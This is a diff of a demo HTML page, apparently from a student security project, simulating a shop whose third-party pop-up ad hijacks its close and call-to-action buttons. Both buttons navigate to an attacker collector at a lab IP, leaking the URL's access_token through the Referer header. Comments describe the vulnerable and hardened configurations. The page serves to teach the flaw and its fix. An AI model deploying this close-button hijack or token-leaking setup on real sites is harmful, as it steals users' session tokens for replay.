@@ -3,27 +3,27 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Mini Shop — Chia sẻ đơn hàng</title>
+<title>Mini Shop — Ưu đãi hôm nay</title>
 <!--
   TRANG TRÌNH DIỄN KB3a (docs/token-design.md §8, docs/scenarios.md). KHÔNG phải một phần của SPA.
-  Mô phỏng một trang "tưởng vô hại" mà nạn nhân mở, nhưng URL lại chứa access token (?access_token=)
-  — đúng thứ mà app ở Before CỐ Ý chấp nhận khi TOKEN_IN_URL=on.
 
-  Lỗ hổng: trang hiển thị một QUẢNG CÁO POP-UP, và creative (ảnh) của quảng cáo được tải từ MÁY KHÁC
-  (máy tấn công). Khi Referrer-Policy là unsafe-url (Nginx đặt theo cờ TOKEN_IN_URL, xem
-  deploy/nginx/snippets/referrer_on.conf), trình duyệt gửi NGUYÊN URL hiện tại — kèm cả ?access_token=
-  — trong header Referer sang máy tấn công. Máy đó đọc Referer, lấy token, phát lại.
+  KỊCH BẢN (đổi theo góp ý GVHD tuần 9): trang web bán hàng có một QUẢNG CÁO của BÊN THỨ BA chèn lên.
+  Nạn nhân mở trang qua một liên kết mà trên URL có sẵn ?access_token= (link chia sẻ / email ưu đãi).
+  Trong quảng cáo có nút "×" để đóng, nhưng bấm × KHÔNG chỉ đóng — nó MỞ SANG MỘT TRANG KHÁC (malvertising
+  "close button hijack"). Trang mở ra chính là máy thu thập của kẻ tấn công (attacks/kb3a_collector.py).
 
-  Cơ chế rò rỉ GIỐNG HỆT bản ảnh 1×1 cũ: một request ảnh cross-origin kéo theo header Referer. Khác biệt
-  duy nhất là creative được trình bày như một banner quảng cáo pop-up thật (theo góp ý GVHD tuần 5–6, G3c)
-  thay cho pixel ẩn — để kịch bản giống một quảng cáo đời thực mà người dùng hay gặp.
+  CƠ CHẾ RÒ RỈ: cú điều hướng sang trang kẻ tấn công là một request HTTP cấp cao nhất, trình duyệt tự gắn
+  header Referer. Ở Before (TOKEN_IN_URL=on) Nginx đặt Referrer-Policy: unsafe-url cho /kb3a/
+  (deploy/nginx/snippets/referrer_on.conf) nên Referer mang NGUYÊN URL hiện tại — kèm cả ?access_token=.
+  Máy kia đọc Referer, tách token, phát lại. Dùng Burp proxy trình duyệt nạn nhân: request điều hướng này
+  hiện rõ trong HTTP history, nhìn thấy token nằm trong header Referer — trực quan hơn ảnh 1×1 cũ.
 
-  After (TOKEN_IN_URL=off): Nginx KHÔNG đặt unsafe-url nên trình duyệt dùng mặc định
+  After (TOKEN_IN_URL=off): không có unsafe-url nên trình duyệt dùng mặc định
   strict-origin-when-cross-origin → sang origin khác chỉ gửi origin, không gửi query → token không lộ.
-  Ngoài ra app After cũng từ chối ?access_token= hẳn.
+  Ngoài ra app After từ chối ?access_token= hẳn, và DPOP=on khiến token lộ cũng không dùng được ở máy khác.
 
-  Trang này chỉ hiển thị để dạy; nó KHÔNG tự gửi token đi đâu ngoài việc tải ảnh quảng cáo (chính là
-  hành vi rò rỉ).
+  Creative quảng cáo ở đây vẽ bằng CSS (không tải ảnh ngoài) để chỉ còn DUY NHẤT một vệt rò: cú bấm ×.
+  Trang chỉ để dạy; nó không tự gửi token đi đâu cho tới khi nạn nhân bấm × (hoặc nút nhận ưu đãi).
 -->
 <style>
   :root { color-scheme: light dark; }
@@ -39,35 +39,45 @@
   table { width: 100%; border-collapse: collapse; }
   td { padding: 4px 6px; vertical-align: top; border-bottom: 1px solid #e3e6eb; }
   td:first-child { white-space: nowrap; color: #667085; width: 9rem; }
+  .shop-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; }
+  .shop-item { background: #fff; border: 1px solid #e3e6eb; border-radius: 10px; padding: 12px; text-align: center; }
+  .shop-item .thumb { height: 72px; border-radius: 8px; background: linear-gradient(135deg,#c7d2fe,#93c5fd); margin-bottom: 8px; }
 
-  /* Lớp phủ pop-up quảng cáo */
+  /* Lớp phủ pop-up quảng cáo bên thứ ba */
   .overlay { position: fixed; inset: 0; background: rgba(0,0,0,.55); display: none;
              align-items: center; justify-content: center; z-index: 1000; }
   .overlay.show { display: flex; }
   .ad { position: relative; width: min(92vw, 420px); background: #fff; border: 1px solid #e3e6eb;
         border-radius: 12px; overflow: hidden; box-shadow: 0 12px 40px rgba(0,0,0,.35); }
   .ad-label { position: absolute; top: 8px; left: 8px; font-size: .68rem; letter-spacing: .04em;
-              background: rgba(0,0,0,.55); color: #fff; padding: 2px 7px; border-radius: 4px; }
+              background: rgba(0,0,0,.55); color: #fff; padding: 2px 7px; border-radius: 4px; z-index: 2; }
   .ad-close { position: absolute; top: 6px; right: 8px; width: 28px; height: 28px; border: 0;
               border-radius: 50%; background: rgba(0,0,0,.55); color: #fff; font-size: 1.1rem;
-              line-height: 1; cursor: pointer; }
-  .ad-media { display: block; width: 100%; min-height: 220px; background: #eef1f5; object-fit: cover; }
+              line-height: 1; cursor: pointer; z-index: 2; }
+  .ad-media { display: flex; align-items: center; justify-content: center; width: 100%; height: 220px;
+              background: linear-gradient(135deg,#f97316,#d64545); color: #fff; font-size: 2.1rem; font-weight: 800; }
   .ad-body { padding: 12px 16px 16px; }
   .ad-body b { font-size: 1.05rem; }
   .ad-cta { display: inline-block; margin-top: 8px; background: #d64545; color: #fff; text-decoration: none;
-            padding: 8px 16px; border-radius: 8px; font-weight: 600; }
+            padding: 8px 16px; border-radius: 8px; font-weight: 600; cursor: pointer; }
 </style>
 </head>
 <body>
-  <h1>Đơn hàng được chia sẻ với bạn</h1>
-  <p class="muted">Trang mô phỏng dùng cho đồ án (kịch bản KB3a). Mở trang này giống như nạn nhân bấm vào
-    một liên kết chia sẻ mà trên URL có sẵn access token — và trang bật lên một quảng cáo pop-up.</p>
+  <h1>Mini Shop — Ưu đãi hôm nay</h1>
+  <p class="muted">Trang mô phỏng dùng cho đồ án (kịch bản KB3a). Nạn nhân đang xem một trang bán hàng mở từ
+    liên kết có sẵn access token trên URL, và một <b>quảng cáo của bên thứ ba</b> bật lên.</p>
+
+  <div class="shop-grid">
+    <div class="shop-item"><div class="thumb"></div>Áo thun<br><b>199.000₫</b></div>
+    <div class="shop-item"><div class="thumb"></div>Quần jean<br><b>499.000₫</b></div>
+    <div class="shop-item"><div class="thumb"></div>Nón<br><b>89.000₫</b></div>
+  </div>
 
   <div class="card">
     <table>
       <tr><td>URL hiện tại</td><td><code id="here"></code></td></tr>
       <tr><td>Token trên URL</td><td><code id="tok"></code></td></tr>
-      <tr><td>Quảng cáo tải từ</td><td><code id="col"></code></td></tr>
+      <tr><td>Bấm × mở sang</td><td><code id="col"></code></td></tr>
       <tr><td>Referer máy kia nhận</td><td><span id="leak"></span></td></tr>
     </table>
   </div>
@@ -77,17 +87,16 @@
     <p id="explain" class="muted"></p>
   </div>
 
-  <!-- Pop-up quảng cáo. Creative (ad-media) tải từ máy tấn công: đây là hành vi gây rò rỉ Referer.
-       src được gán bằng JS để lấy collector từ query string. -->
-  <div class="overlay" id="overlay">
+  <!-- Pop-up quảng cáo bên thứ ba. Nút × KHÔNG đóng mà điều hướng sang trang kẻ tấn công (close-button hijack). -->
+  <div class="overlay show" id="overlay">
     <div class="ad">
       <span class="ad-label">Quảng cáo</span>
       <button class="ad-close" id="adClose" aria-label="Đóng">×</button>
-      <img class="ad-media" id="pixel" alt="Khuyến mãi">
+      <div class="ad-media">GIẢM 50%</div>
       <div class="ad-body">
         <b>🎁 Mini Shop — Giảm 50% hôm nay!</b>
         <p class="muted">Ưu đãi chỉ trong 24 giờ cho đơn hàng đầu tiên. Nhấn để nhận mã.</p>
-        <a class="ad-cta" href="#" id="adCta">Nhận ưu đãi ngay</a>
+        <a class="ad-cta" id="adCta">Nhận ưu đãi ngay</a>
       </div>
     </div>
   </div>
@@ -96,44 +105,39 @@
   // Không dùng thư viện: trang phải chạy độc lập, chỉ đọc URL của chính nó.
   const params = new URLSearchParams(location.search);
   const token = params.get("access_token");
-  // Máy thu thập (Kali trong lab). HTTPS để tránh bị chặn mixed-content (trang này là HTTPS).
+  // Trang kẻ tấn công (Kali trong lab). HTTPS để điều hướng HTTPS→HTTPS, không lỗi cert chéo trong lab.
   // Cho override qua ?collector= để test trên máy dev.
-  const collector = params.get("collector") || "https://192.168.50.10:8443/p.png";
+  const landing = params.get("collector") || "https://192.168.50.10:8443/uu-dai";
 
   const short = (s) => (s && s.length > 24 ? s.slice(0, 12) + "…" + s.slice(-6) : s);
   document.getElementById("here").textContent = location.href;
   document.getElementById("tok").textContent = token ? short(token) : "(không có)";
-  document.getElementById("col").textContent = collector;
+  document.getElementById("col").textContent = landing;
 
-  // Trình duyệt quyết định Referer theo policy của trang. Ta không đọc được policy đã áp,
-  // nhưng có thể nêu đúng hai khả năng để người xem đối chiếu với máy thu thập.
   const leak = document.getElementById("leak");
   const explain = document.getElementById("explain");
   if (token) {
-    leak.innerHTML = '<span class="warn">Nếu trang mở với Referrer-Policy: unsafe-url → máy kia nhận'
+    leak.innerHTML = '<span class="warn">Nếu trang mở với Referrer-Policy: unsafe-url (Before) → máy kia nhận'
       + ' nguyên URL kèm token.</span><br><span class="ok">Nếu là mặc định (After) → chỉ nhận origin,'
       + ' không có token.</span>';
-    explain.innerHTML = 'Trang vừa bật một <b>quảng cáo pop-up</b> có ảnh tải từ <code>' + collector
-      + '</code>. Trình duyệt tự gửi header <code>Referer</code> kèm theo request ảnh đó. Ở <b>Before</b>'
+    explain.innerHTML = 'Khi nạn nhân bấm <b>×</b> (hoặc "Nhận ưu đãi"), trình duyệt <b>điều hướng</b> sang'
+      + ' <code>' + landing + '</code> và tự gắn header <code>Referer</code>. Ở <b>Before</b>'
       + ' (TOKEN_IN_URL=on) Nginx đặt <code>Referrer-Policy: unsafe-url</code> cho trang này nên Referer'
       + ' chứa cả <code>?access_token=</code>; máy thu thập đọc được token và phát lại. Ở <b>After</b>'
-      + ' token không nằm trên URL và policy mặc định không gửi query sang origin khác.';
+      + ' token không nằm trên URL và policy mặc định không gửi query sang origin khác.'
+      + ' Mở Burp proxy trình duyệt nạn nhân để thấy request điều hướng này cùng header Referer.';
   } else {
     leak.textContent = "—";
     explain.textContent = "URL không có access_token. Thêm ?access_token=<token> để tái hiện kịch bản.";
   }
 
-  // Kích hoạt rò rỉ: gán src để trình duyệt gửi request (kèm Referer) sang máy thu thập, rồi hiện pop-up.
-  const overlay = document.getElementById("overlay");
-  const pixel = document.getElementById("pixel");
-  pixel.src = collector + (collector.includes("?") ? "&" : "?") + "t=" + Date.now();
-  overlay.classList.add("show");
-
-  // Đóng pop-up (ảnh đã tải xong → Referer đã bị gửi; đóng chỉ để giống quảng cáo thật).
-  const close = () => overlay.classList.remove("show");
-  document.getElementById("adClose").addEventListener("click", close);
-  document.getElementById("adCta").addEventListener("click", (e) => { e.preventDefault(); close(); });
-  overlay.addEventListener("click", (e) => { if (e.target === overlay) close(); });
+  // Close-button hijack: bấm × / nút CTA / nền → điều hướng sang trang kẻ tấn công (gửi Referer theo policy).
+  const go = (e) => { if (e) e.preventDefault(); window.location.href = landing; };
+  document.getElementById("adClose").addEventListener("click", go);
+  document.getElementById("adCta").addEventListener("click", go);
+  document.getElementById("overlay").addEventListener("click", (e) => {
+    if (e.target.id === "overlay") go(e);
+  });
 </script>
 </body>
 </html>
